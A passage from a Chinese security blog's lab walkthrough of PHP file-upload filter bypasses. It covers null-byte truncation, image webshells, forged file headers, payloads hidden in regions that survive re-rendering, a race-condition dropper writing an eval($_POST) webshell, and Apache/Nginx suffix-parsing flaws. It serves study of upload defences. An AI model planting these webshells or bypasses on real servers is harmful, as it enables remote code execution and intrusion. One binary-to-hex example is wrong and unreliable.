+<h3 id="绕过原因-2"><a href="#绕过原因-2" class="headerlink" title="绕过原因"></a>绕过原因</h3><p>在C语言中%00是结束符，而php是由C语言为底层写的，因此有许多文件处理函数在遇到\0就认为结束了，因此后面的路径就被废弃了。</p>
+<h3 id="补充：ASCII"><a href="#补充：ASCII" class="headerlink" title="补充：ASCII"></a>补充：ASCII</h3><p>首先我们要知道我们平常所用的数字，字母，符号，计算机都是不认识的（计算机只认识数字）所以聪明的人类就发明了ASCII编码表（所有数字，字母等包括一些特殊控制字符都有专属的ASCII码）</p>
+<h4 id="ASCII码来源"><a href="#ASCII码来源" class="headerlink" title="ASCII码来源"></a>ASCII码来源</h4><p>首先先用7位二进制（一共可以表示128种情况）来表示所有字符，再后来为了让计算机更好的运行（在计算机中以字节来储存对齐，而一个字节是8个二进制）所以会在7位2进制前加一个0，从而刚好符合一个字节，再后来为了更方便观看，人们用Hex（16进制）来表示ASCII码因为一个Hex相当于4个二进制，两个Hex就可以表示一个完整的ASCII码了（因此在计算机里面，是先由ASCII(2进制源码）—&gt;ASCII(10进制）—&gt;ASCII(16进制））</p>
+<p>补充：在我们人脑中2进制（原始ASCII码）转换16进制不需要通过10进制，直接4位映射即可，例如：</p>
+<p><code>01011111</code>，我们把它分成两部分：<code>0101</code> 和 <code>1111</code>，分别对应 Hex 的 <code>A</code> 和 <code>F</code>。</p>
+<h4 id="作用"><a href="#作用" class="headerlink" title="作用"></a>作用</h4><p>根据用途来查ASCII的10进制和16进制，一般情况下说ASCII默认为其10进制，说Hex才为其16进制</p>
+<h4 id="URL编码"><a href="#URL编码" class="headerlink" title="URL编码"></a>URL编码</h4><p>了解了ASCII，已知URL编码是用来传输的，在传输中为了防止产生歧义（比如说像’？’，在URL中看到’？’它就以为要开始传输了，所以在URL编码中除了常见的英文字母和数字还有少数’安全符号’前面都要加上%）</p>
+<p>所以其基本格式为 %+ASCII(Hex)</p>
+<h2 id="13-白名单（POST-00绕过）"><a href="#13-白名单（POST-00绕过）" class="headerlink" title="13.白名单（POST%00绕过）"></a>13.白名单（POST%00绕过）</h2><h3 id="背景介绍"><a href="#背景介绍" class="headerlink" title="背景介绍"></a>背景介绍</h3><p>POST变量传参在不同Content-Type(请求头里面的)类型下其交互方式有所差异，</p>
+<p>例如：</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/pass12.php</span> <span class="meta">HTTP/1.1</span></span><br><span class="line"><span class="attribute">Content-Type</span><span class="punctuation">: </span>application/x-www-form-urlencoded(普通表单）</span><br><span class="line"></span><br><span class="line"><span class="language-freedesktop"><span class="attr">save_path</span><span class="operator">=</span>../upload/shell.php //此处交互要用Key<span class="operator">=</span>valve</span></span><br></pre></td></tr></table></figure>
+
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/pass12.php</span> <span class="meta">HTTP/1.1</span></span><br><span class="line"><span class="attribute">Content-Type</span><span class="punctuation">: </span>multipart/form-data（带文件上传的表单）; boundary=----boundary</span><br><span class="line"></span><br><span class="line"><span class="language-dart">------boundary</span></span><br><span class="line"><span class="language-dart"><span class="title class_">Content</span>-<span class="title class_">Disposition</span>: form-data; name=<span class="string">&quot;save_path&quot;</span></span></span><br><span class="line"><span class="language-dart"></span></span><br><span class="line"><span class="language-dart">../upload/  <span class="comment">//此时Key要写在Content-Disposition里面的name里，而=内容空一行再写</span></span></span><br></pre></td></tr></table></figure>
+
+<p>且在请求体里不能像在URL里面一样用URL编码，其要在对应Hex里输入00，00在ASCII里面表示空字节。</p>
+<h3 id="环境前提-2"><a href="#环境前提-2" class="headerlink" title="环境前提"></a>环境前提</h3><p>php版本，配置与GET的%00绕过相同。</p>
+<h3 id="绕过操作-2"><a href="#绕过操作-2" class="headerlink" title="绕过操作"></a>绕过操作</h3><p>先抓包，找到POST的交互处，构造对应文件后缀</p>
+<p><img src="/images/file-upload-09.png" alt="图10"></p>
+<p>这里我们可以多写一个a方便定位（字符a的Hex—&gt;61）</p>
+<p><img src="/images/file-upload-10.png" alt="图11"></p>
+<p>改成00即可</p>
+<h3 id="绕过原因-3"><a href="#绕过原因-3" class="headerlink" title="绕过原因"></a>绕过原因</h3><p>与GET相同，在ASCII(hex)里00对应空字节。</p>
+<h2 id="14-图片马绕过"><a href="#14-图片马绕过" class="headerlink" title="14.图片马绕过"></a>14.图片马绕过</h2><h3 id="图片马的制作（未二次渲染可用）"><a href="#图片马的制作（未二次渲染可用）" class="headerlink" title="图片马的制作（未二次渲染可用）"></a>图片马的制作（未二次渲染可用）</h3><h4 id="方法一：cmd拼接"><a href="#方法一：cmd拼接" class="headerlink" title="方法一：cmd拼接"></a>方法一：cmd拼接</h4><p>首先准备一个webshell（我的是1314.php)，还有一个图片（我的是xd.jpg）</p>
+<p>打开cmd输入:</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">copy 1314.php/a+xd.jpg/b xdma.jpg //最后这个是指定生成一个图片马</span><br></pre></td></tr></table></figure>
+
+<p>注意：这里面的空格很重要，第一个：命令和参数之间一定要有空格</p>
+<p>第二个：两个文件名之间必须要有空格。</p>
+<p>其中&#x2F;a或&#x2F;b是对文件的处理方式（&#x2F;a是以文本模式读取，&#x2F;b是以二进制模式读取）</p>
+<p>当webshell在前，则图片马内webshell在开头；当webshell在后，则图片马内webshell在结尾。</p>
+<h4 id="方法2：BP抓包改"><a href="#方法2：BP抓包改" class="headerlink" title="方法2：BP抓包改"></a>方法2：BP抓包改</h4><p>这个方法相较来说更灵活方便，先上传一张图片，再抓包在其中插入webshell.</p>
+<h3 id="环境前提-3"><a href="#环境前提-3" class="headerlink" title="环境前提"></a>环境前提</h3><p>图片马一定要配合文件包含漏洞一起使用才可行。</p>
+<h3 id="绕过缺点"><a href="#绕过缺点" class="headerlink" title="绕过缺点"></a>绕过缺点</h3><p>总所周知图片在传输时会有大量的乱码，其中可能会出现”&lt;?”像这种php语言的开头，当我们利用include()</p>
+<p>来执行时则会使php报错，从而执行不成功。因此在条件允许的情况下（比如是图片头校验）我们不第一考虑使用图片马。</p>
+<h2 id="15-文件头绕过"><a href="#15-文件头绕过" class="headerlink" title="15.文件头绕过"></a>15.文件头绕过</h2><h3 id="绕过前提"><a href="#绕过前提" class="headerlink" title="绕过前提"></a>绕过前提</h3><p>文件校验一定要是图片头检验，比如说</p>
+<p><img src="/images/file-upload-11.png" alt="图12"></p>
+<p>只检验前面两字节，因此我们可以在我们的webshell前面加上对应头部从而来绕过（除了GIF可以直接用文本添加其他的都要改hex）</p>
+<p>这里方式很多自行选择：</p>
+<p>1.可以直接bp抓webshell的包，在对应hex直接改</p>
+<p>2.可以下载应用010 Editor可以改hex</p>
+<p><img src="/images/file-upload-12.png" alt="图13"></p>
+<p>3.也可以在VScode里面添加插件Hex Editor</p>
+<p><img src="/images/file-upload-13.png" alt="图14"></p>
+<h3 id="绕过操作-3"><a href="#绕过操作-3" class="headerlink" title="绕过操作"></a>绕过操作</h3><h4 id="1-GIF头"><a href="#1-GIF头" class="headerlink" title="1.GIF头"></a>1.GIF头</h4><p><img src="/images/file-upload-14.png" alt="图15"></p>
+<p>直接用文本形式写即可。</p>
+<h4 id="2-PNG头"><a href="#2-PNG头" class="headerlink" title="2.PNG头"></a>2.PNG头</h4><p><img src="/images/file-upload-15.png" alt="图16"></p>
+<p>我习惯在前面写几个a来标记位置（这里其实没必要）</p>
+<p><img src="/images/file-upload-16.png" alt="图17"></p>
+<p>这里在前面添加PNG头即可（注意：一定要在hex模式下保存，如果在普通编辑模式下保存，他不认识”89”</p>
+<p>因此会在hex前添加 EF BF BD 从而会使上传出错）</p>
+<h4 id="3-JPG头"><a href="#3-JPG头" class="headerlink" title="3.JPG头"></a>3.JPG头</h4><p><img src="/images/file-upload-17.png" alt="图18"></p>
+<p>操作同上。</p>
+<h4 id="4-文件包含漏洞利用"><a href="#4-文件包含漏洞利用" class="headerlink" title="4.文件包含漏洞利用"></a>4.文件包含漏洞利用</h4><p>先进入指定页面</p>
+<p><img src="/images/file-upload-18.png" alt="图19"></p>
+<p>利用键名file传参，因为我们上传的webshell最后会被保存为相应图片后缀，正常情况下服务器不会将其作php解析，因此我们这里利用include函数来执行webshell，因此利用file传入webshell储存的相对路径来执行。</p>
+<p><img src="/images/file-upload-19.png" alt="图20"></p>
+<p><img src="/images/file-upload-20.png" alt="图21"></p>
+<p><img src="/images/file-upload-21.png" alt="图22"></p>
+<p>注意：在蚁剑要以文件包含漏洞路径来打开，复制上面的的路径即可(别复制我图片里的，是你自己打开页面的路径)    如下：</p>
+<p><img src="/images/file-upload-22.png" alt="图23"></p>
+<h3 id="绕过原因-4"><a href="#绕过原因-4" class="headerlink" title="绕过原因"></a>绕过原因</h3><p>主要利用了三种图片形式其开头有固定字节，而此处文件校验刚好只检查开头字节，因此我们可以通过伪造开头来绕过（当然直接用合成图片马也可以，这里为什么不合成请看上面的绕过缺点）</p>
+<h2 id="16-二次渲染"><a href="#16-二次渲染" class="headerlink" title="16.二次渲染"></a>16.二次渲染</h2><h3 id="前言-1"><a href="#前言-1" class="headerlink" title="前言"></a>前言</h3><p>利用函数imagecreatefromjpeg&#x2F;imagecreatefrompng&#x2F;imagecreatefromgif对上传图片进行渲染，其为一种高级文件上传风险防御，首先其对所上传图片要求极高，上函数会对图片内组成部分进行检查（伪造图片头失效），一旦缺少相应部分便会返回false，且其会对图片进行再渲染，其内部多数部分会被改变，导致常规的图片马和webshell很难生效。</p>
+<h3 id="绕过方法"><a href="#绕过方法" class="headerlink" title="绕过方法"></a>绕过方法</h3><p>主要利用图片中的不变区，比如：GIF的颜色表。先上传一张图片，保存渲染后的图片再用 010Editor中的</p>
+<p>Compare部分进行比较。</p>
+<p><img src="/images/file-upload-23.png" alt="图24"></p>
+<p>寻找恒定不变区在其中插入webshell</p>
+<h3 id="须知"><a href="#须知" class="headerlink" title="须知"></a>须知</h3><p>在二次渲染中不同图片形式难度不同，GIF&gt;PNG&gt;JPEG ,其中jpeg想通过手动插入基本不可能，因为其压缩方式为DCT有损，渲染后数据基本全部重新生成。</p>
+<h4 id="1-GIF"><a href="#1-GIF" class="headerlink" title="1.GIF"></a>1.GIF</h4><p>其存在颜色表，在二次渲染时存在部分不变，利用010editor对比一下即可</p>
+<p><img src="/images/file-upload-24.png" alt="图25"></p>
+<p>对比上下，发现大量相同就大概率可行，其稳定区一般显示蓝色，有时候可能因为点了什么可能是黄色</p>
+<p><img src="/images/file-upload-25.png" alt="图26"></p>
+<p>总之找到大量相同处再尝试插入多试即可。</p>
+<p><img src="/images/file-upload-26.png" alt="图27"></p>
+<p>记住在php和eval之间一定要有空格，否则有语法错误。</p>
+<h4 id="2-PNG"><a href="#2-PNG" class="headerlink" title="2.PNG"></a>2.PNG</h4><p>正常情况下一般的PNG图片也很难手动插入（其不存在大量不变区），但是在其索引模式下，其内部含有PLTE区（类似GIF的颜色表），其满足大量不变区和改变不损坏图片的性质。想获得索引形式的图片可以去网上下一些PNG的图标或贴纸（要判断一下）</p>
+<p><img src="/images/file-upload-27.png" alt="图28"></p>
+<p>看到旁边有PLTE即可。</p>
+<p>这里我手动改了，但是还要手动修复CRC太繁琐不建议手动操作。</p>
+<p>最终我让ai帮我写入。</p>
+<p><img src="/images/file-upload-28.png" alt="图29"></p>
+<h4 id="3-jpeg"><a href="#3-jpeg" class="headerlink" title="3.jpeg"></a>3.jpeg</h4><p>手动基本没可能，只能用脚本对图片进行暴力扫描（每张图片都不一样）并插入。</p>
+<p>我这里直接让ai帮我插入了</p>
+<p><img src="/images/file-upload-29.png" alt="图30"></p>
+<h3 id="绕过操作-4"><a href="#绕过操作-4" class="headerlink" title="绕过操作"></a>绕过操作</h3><p>与前面基本相同这里就不过多赘叙了。</p>
+<h3 id="绕过原因-5"><a href="#绕过原因-5" class="headerlink" title="绕过原因"></a>绕过原因</h3><p>主要是利用渲染后不变的区域植入webshell。</p>
+<h2 id="17-条件竞争绕过"><a href="#17-条件竞争绕过" class="headerlink" title="17.条件竞争绕过"></a>17.条件竞争绕过</h2><h3 id="核心原理"><a href="#核心原理" class="headerlink" title="核心原理"></a>核心原理</h3><p>这一关主要运用rename函数进行防护，rename函数本身没有问题，主要是利用其代码整体上的漏洞</p>
+<p><img src="/images/file-upload-30.png" alt="图31"></p>
+<p>很明显其代码安排的顺序有问题，虽然后面利用了白名单加函数rename防护，但是在此之前，我们上传的未经防护已经确确实实放入了最终路径$upload_file，即使其存在时间非常短，但是我们依旧可以利用这一点来执行我们传入的代码，并执行让其写入一个webshell</p>
+<h3 id="绕过准备"><a href="#绕过准备" class="headerlink" title="绕过准备"></a>绕过准备</h3><p>这里因为我们上传的webshell不能长久存活，所以我们得构建一个特殊的webshell</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="title function_ invoke__">file_put_contents</span>(<span class="string">&#x27;thy.php&#x27;</span>,<span class="string">&#x27;&lt;?php @eval($_POST[&quot;thy&quot;]);?&gt;&#x27;</span>);</span><br><span class="line"><span class="meta">?&gt;</span></span><br><span class="line"><span class="comment">//这里面的引号一定要注意，一般外层用单，内层用双。</span></span><br></pre></td></tr></table></figure>
+
+<p>补充：在apache加fastCGL模式下我们的工作目录默认是根目录（根目录在小皮里看）</p>
+<p><img src="/images/file-upload-31.png" alt="图32"></p>
+<p>想改也可以自己改：文件资源管理器打开</p>
+<p>我的路径是：D:\Drivers\xiaopi\phpstudy_pro\Extensions\Apache2.4.39\conf\vhosts\upload_80.conf</p>
+<p><img src="/images/file-upload-32.png" alt="图33"></p>
+<p><img src="/images/file-upload-33.png" alt="图34"></p>
+<p>这里已经指定了上传的路径，所以等下访问要加上&#x2F;upload&#x2F;</p>
+<p>此webshell可以帮助我们在服务器里写一个永久webshell，对·于操作我们可以知道，只要我们成功访问该php文件就可以使服务器执行它了。</p>
+<h3 id="操作过程"><a href="#操作过程" class="headerlink" title="操作过程"></a>操作过程</h3><p>我们的目标就是在我们上传的webshell被删掉前访问它，这里主要利用BP的Intruder模块操作</p>
+<p>先写入一个原webshel上传再用BP抓包</p>
+<p>发送到bp的Intruder模块</p>
+<p><img src="/images/file-upload-34.png" alt="图35"></p>
+<p>在payload type里面选择Null payloads</p>
+<p><img src="/images/file-upload-35.png" alt="图36"></p>
+<p>我这里是发送2000条</p>
+<p><img src="/images/file-upload-36.png" alt="图37"></p>
+<p>且并发20条。</p>
+<p><img src="/images/file-upload-37.png" alt="图38"></p>
+<p>这里再抓一个访问的包（要输入原webshell的位置），以对其进行疯狂访问</p>
+<p><img src="/images/file-upload-38.png" alt="图39"></p>
+<p>发送数量同上，并发次数也同上。</p>
+<p>然后先发送原webshell再马上访问，最后发现出现200即成功。</p>
+<p><img src="/images/file-upload-39.png" alt="图40"></p>
+<p>再访问file_put_contents函数里你写的shell.php(我这里是thy.php)</p>
+<p>再用蚁剑连接即可。</p>
+<h3 id="绕过原因-6"><a href="#绕过原因-6" class="headerlink" title="绕过原因"></a>绕过原因</h3><p>此处主要利用代码排序不当，在进行文件的校验和删除时其就已经将上传的文件传入最终路径了（虽然时间很短但是也可以被利用。</p>
+<h3 id="额外发现"><a href="#额外发现" class="headerlink" title="额外发现"></a>额外发现</h3><p>在php版本5.4.45nts下其存在一个BUG在上传（原webshell可能会被卡进去，就是直接传入了）</p>
+<p>所以这里也可以利用这个特性绕过</p>
+<p>这里发送总数量好像有影响（建议两个都发2000条）</p>
+<h2 id="18-apache解析漏洞（条件竞争）"><a href="#18-apache解析漏洞（条件竞争）" class="headerlink" title="18.apache解析漏洞（条件竞争）"></a>18.apache解析漏洞（条件竞争）</h2><h3 id="原理"><a href="#原理" class="headerlink" title="原理"></a>原理</h3><p>利用apache在<strong>解析后缀时从右往左的特性</strong>，其在mod_php下遇到其解析不了的后缀会再往前看，可以在php后添上.7z再利用同上的条件竞争。</p>
+<h3 id="注意-1"><a href="#注意-1" class="headerlink" title="注意"></a>注意</h3><p>此题在fastCGL模式下是无法利用此方法绕过的通过的。</p>
+<h2 id="19-数组绕过"><a href="#19-数组绕过" class="headerlink" title="19.数组绕过"></a>19.数组绕过</h2><p>代码审计，主要利用$a[count($a)-1]在非自动索引的情况下可被人为控制。</p>
+<p>（这题把源码看懂即可）</p>
+<p><img src="/images/file-upload-40.png" alt="图41"></p>
+<p>可以利用$a[count($a)-1]找不到，从而只返回thy.php.在windows里点和空格会自动被去除</p>
+<p><img src="/images/file-upload-41.png" alt="图42"></p>
+<p>也可以利用$a[count($a)-1]使最后输出thy.php.thy.php</p>
+<h2 id="20-Nginx路径解析漏洞"><a href="#20-Nginx路径解析漏洞" class="headerlink" title="20.Nginx路径解析漏洞"></a>20.Nginx路径解析漏洞</h2><p>在WEB服务器为NGINX时其可能存在路径解析漏洞，此处可以利用来进行执行图片马中的php（相当于存在一个文件包含漏洞），在Nginx下：</p>
+<p>其会以最右边的文件后缀来匹配处理器，如果有多文件会依次从右边寻找到第一个有效文件并执行。</p>
+<p>此处我们先上传含有木马的图片马，在访问该图片不过此处要利用该解析漏洞，在图片马后面再添加一个不存在的php文件，让Nginx将该次传输数据交给php解析器，在发现最右边的php文件不存在，其就会往左边一个解析，这样即将隐藏在图片中的木马运行成功。</p>
+<p><strong>注意：</strong></p>
+<p>此处还有一些问题未明了，这里目前推荐适用system函数进行rce命令执行（因为传常规webshell会因为没有POST传参而报错）</p>
+<h2 id="21-Apache-mod-php中的AddHandler贪婪机制"><a href="#21-Apache-mod-php中的AddHandler贪婪机制" class="headerlink" title="21.Apache+mod_php中的AddHandler贪婪机制"></a>21.Apache+mod_php中的<strong>AddHandler贪婪机制</strong></h2><p><strong>Apache</strong>服务器其在识别文件后缀时会识别所有的后缀,其并不是简单的从左往右或从右往左.</p>
+<p><strong>核心：</strong></p>
+<blockquote>
+<p><strong>注意</strong></p>
+<p><strong>AddHandler的贪婪机制：只要路径中有.php就会被分配给php处理器执行.</strong></p>
+</blockquote>
+<p>例如：</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://target.com/shell.php.png</span><br></pre></td></tr></table></figure>
+
+<p><strong>mod_php</strong>模式下php直接作为<strong>Aapche</strong>的一个模块运行（fastCGL则是一个独立的后端进程）</p>
+<p>在配置上mod_php默认配置为：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">AddHandler application/x-httpd-php .php</span><br></pre></td></tr></table></figure>
+
+<p>其在后缀的匹配上也更**“贪婪”**当文件有多后缀时只要一个匹配到了php解析器的规则都会被当成php执行。</p>
+<p>例如：thy.jpg.php.txt   也会被视为php文件执行。</p>
+<p><strong>注意：</strong></p>
+<p>mod_php模式先天自带的安全问题导致其几乎不被在实际业务中使用。</p>
+<p>PHP 官方明确警告：PHP 官方文档已经明确指出，“不要在新安装中使用 mod_php”，并建议所有现代部署都改用 PHP-FPM。文档甚至保留了 mod_php 的页面，仅仅是为了历史参考和极少数特殊情况。</p>
+<p>而因fastCGL的安全性也使得其成为主流选择。</p>
+<h2 id="完结"><a href="#完结" class="headerlink" title="完结"></a>完结</h2><p>有什么不懂的可问随时奉陪。</p>
+<pre><code>                                                                               ———Thy，2026.8.21
+</code></pre>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://thyxxaq.github.io/2026/12/09/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" data-id="cuidEAxzVu8GT3O-CZb1UtOLs" data-title="文件上传" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/WEB/" rel="tag">WEB</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" rel="tag">文件上传</a></li></ul>
+
+    </footer>
+  </div>
+  
+    
+<nav id="article-nav">
+  
+  
+    <a href="/2026/12/09/Hello-World/" id="article-nav-older" class="article-nav-link-wrap">
+      <strong class="article-nav-caption">后一篇</strong>
+      <div class="article-nav-title">Hello World</div>
+    </a>
+  
+</nav>
+
+  
+</article>
+
+
+</section>
+        
+          <aside id="sidebar">
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">分类</h3>
+    <div class="widget">
+      <ul class="category-list"><li class="category-list-item"><a class="category-list-link" href="/categories/WEB/">WEB</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">标签</h3>
+    <div class="widget">
+      <ul class="tag-list" itemprop="keywords"><li class="tag-list-item"><a class="tag-list-link" href="/tags/WEB/" rel="tag">WEB</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" rel="tag">文件上传</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">标签云</h3>
+    <div class="widget tagcloud">
+      <a href="/tags/WEB/" style="font-size: 10px;">WEB</a> <a href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" style="font-size: 10px;">文件上传</a>
+    </div>
+  </div>
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">归档</h3>
+    <div class="widget">
+      <ul class="archive-list"><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/12/">十二月 2026</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">最新文章</h3>
+    <div class="widget">
+      <ul>
+        
+          <li>
+            <a href="/2026/12/09/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/">文件上传</a>
+          </li>
+        
+          <li>
+            <a href="/2026/12/09/Hello-World/">Hello World</a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+
+  
+</aside>
+        
+      </div>
+      <footer id="footer">
+  
+  <div class="outer">
+    <div id="footer-info" class="inner">
+      
+      &copy; 2026 Thyxxaq<br>
+      Powered by <a href="https://hexo.io/" target="_blank">Hexo</a>
+    </div>
+  </div>
+</footer>
+
+    </div>
+    <nav id="mobile-nav">
+  
+    <a href="/" class="mobile-nav-link">Home</a>
+  
+    <a href="/archives" class="mobile-nav-link">Archives</a>
+  
+</nav>
+    
+
+
+<script src="/js/jquery-3.6.4.min.js"></script>
+
+
+
+  
+<script src="/fancybox/jquery.fancybox.min.js"></script>
+
+
+
+
+<script src="/js/script.js"></script>
+
+
+
+
+
+  </div>
+</body>
+</html>
